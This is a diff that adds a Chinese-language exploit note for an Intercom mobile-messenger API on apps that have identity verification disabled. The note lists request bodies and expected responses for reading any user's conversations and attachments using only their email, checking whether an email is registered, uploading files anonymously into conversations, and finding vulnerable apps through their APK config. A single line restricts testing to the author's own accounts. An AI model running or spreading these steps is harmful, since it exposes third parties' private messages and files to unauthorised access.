@@ -1,0 +1,35 @@
+### 端点（基址 https://<app_id>-android.mobile-messenger.eu.intercom.io/messenger/mobile）
+所有请求只需：
+  Authorization: Basic base64("<app_id>:android_sdk-<客户端常量>")
+  Content-Type: application/json
+不要带任何用户 Cookie/hmac。
+
+### 1) 读他人会话（核心）
+POST /conversations/{conversation_id}
+{"app_id":"<app_id>","user":{"email":"<victim_email>","type":"user"}}
+→ 200，响应 user 回显 intercom_id/encrypted_user_id/user_id；conversation_parts 含全部消息；
+  附件在 body[].url，形如 https://downloads.intercomcdn.eu/i/o/<app_id>/<cid>/<hash>/<file>?expires=..&signature=..&req=..
+  直接匿名 GET 该 URL → 200 原始字节（req 是一次性 token，过期/重放 → 410）。
+
+### 2) 列会话 / 改状态（同样 email-only）
+POST /conversations/inbox   {"app_id":..,"user":{"email":..,"type":"user"}} → 200 contact + conversation_page
+POST /conversations/{id}/read   email-only → 200
+POST /conversations/unread      email-only → 200
+任意不存在 email 调 inbox → 200 且自动新建 contact（可用来判断 email 是否已存在：已存在返回原 intercom_id 与历史会话）。
+
+### 3) 上传附件并挂进会话（匿名可做）
+POST /uploads {"app_id":..,"user":{...},"upload":{"original_filename":"x.png","size_in_bytes":N,"content_type":"image/png"},"include_metadata":true}
+ → 200 返回 key/aws_access_key/policy/signature/public_url（S3 POST 凭据）
+multipart POST public_url 的 host（uploads.intercomcdn.eu），字段 key/acl/Content-Type/AWSAccessKeyId/policy/signature/success_action_status/x-amz-meta-safe_app_id/file → 201，ETag==md5(file)
+POST /conversations/{id}/reply {"blocks":[{"type":"image","url":"<public_url>","width":1,"height":1}], "message_type":"comment", ...} → 200，服务端按对象重签为新的会话内 URL。
+坑：用 attachmentList 块会 400 "Attachment ID does not match the URL ID"，改用 image 块。
+
+### 4) 判定是否有洞
+GET 移动端 config 或从 APK/AAB 里找 "identity_verification_enabled":false；有值且为 false → 可用。
+若为 true，请求须带服务端计算的 user_hash（HMAC-SHA256(secret,user_id)），无 secret 打不了。
+
+### 判据/坑
+- email-only 读会话是 200；换成不属于该会话的 email 返回 404（与随机 id 同形），以此做阴性对照。
+- reply 仅 email 时返回 500（写消息需要更全身份），不要把它当成漏洞失效。
+- 只作定向验证：不要把真实第三方 email 写进脚本或结果；测试用自建账号，拿到附件后比对 md5 证明是原始字节。
+- Python 环境若走抓包代理，unset 代理后 verify=False 仍可能 SSLCertVerificationError；保留代理 env 且用平台 CA（REQUESTS_CA_BUNDLE）最稳。
